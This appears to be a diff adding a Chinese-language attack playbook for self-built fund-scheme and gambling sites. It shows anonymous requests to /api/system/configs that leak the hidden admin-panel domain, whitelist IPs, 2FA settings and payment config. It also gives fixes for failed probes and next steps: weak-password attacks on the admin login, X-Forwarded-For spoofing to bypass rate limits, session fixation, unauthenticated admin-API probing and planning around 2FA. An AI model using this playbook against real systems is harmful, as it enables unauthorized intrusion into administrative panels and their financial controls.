@@ -1,0 +1,47 @@
+# 自研资金站 /api/system/configs 匿名泄露后台独立域名（后台入口定位）
+
+## 适用/前置
+- 自研资金盘/博彩站群（Laravel 后端常见），前台 JSON API（/api/*）承载展示数据。
+- 无需任何凭据（匿名、无 Cookie/Token）。
+- 本机若挂代理导致 DNS fake-ip 劫持，加 `--noproxy '*'` 直连；带浏览器 UA。
+
+## 判据（请求与回显）
+1) 匿名读运营配置：
+ ```
+ GET /api/system/configs?group=system HTTP/1.1
+ Host: <前台域名>
+ User-Agent: Mozilla/5.0
+ ```
+ 期望 200，body 形如：
+ ```json
+ {"status":"success","data":{
+ "site_domain":"https://<独立后台域名>",
+ "is_system_maintenance":"0",
+ "system_maintenance_whitelist":"127.0.0.1|203.0.113.178",
+ ...(2FA 开关/提现限额等)
+ }}
+ ```
+ → 若 `data.site_domain` 与前台域不同，即「后台入口定位级泄露」。
+
+2) 校验后台域名确实是管理面板：
+ ```
+ GET / HTTP/1.1
+ Host: <site_domain 的主机名>
+ ```
+ 期望 200，HTML 含 `<title>... 管理控制中心</title>` 且 `<meta name="csrf-token" content="...">`（Laravel 特征）。
+
+3) 延伸：把 `group` 换成 site/finance/payment/mail/withdraw 等再打一遍，常有同源匿名可读分组（2FA 开关、提现上下限、支付通道配置）。
+
+## 成立标准
+- 匿名即可读到 `site_domain`（非本站域）→ 后台入口已定位；
+- 该域名能正常返回后台登录/错误页（200 + csrf-token）→ 确认后台面板真实存在，可转入后台弱口令/鉴权绕过/API 面测绘。
+
+## 常见失败原因
+- 403/Cloudflare 挑战：补桌面 UA、Accept: application/json、Referer。
+- 返回 SPA 外壳（HTML）：被 fake-ip 劫持，改 `--noproxy '*'` 或 `--resolve` 钉真实 IP。
+- `data` 为空 / group 不识别：试无参数、或其它 group 名；接口可能存在但分组名不同。
+- site_domain 为 null：该版本未把域名纳入配置，或该字段走鉴权，改用前端 bundle grep 找后台域名。
+
+## 后续攻击面（拿到后台域名后）
+- 该独立域即为后台控制中心，优先做后台登录页定位 → 弱口令 / 登录限速（常见按 XFF 计键可伪造）/ 会话固定 / 后台 API 未鉴权探测。
+- 结合同接口泄露的「2FA 开关」判断后台是否强制 2FA，规划突破路线。
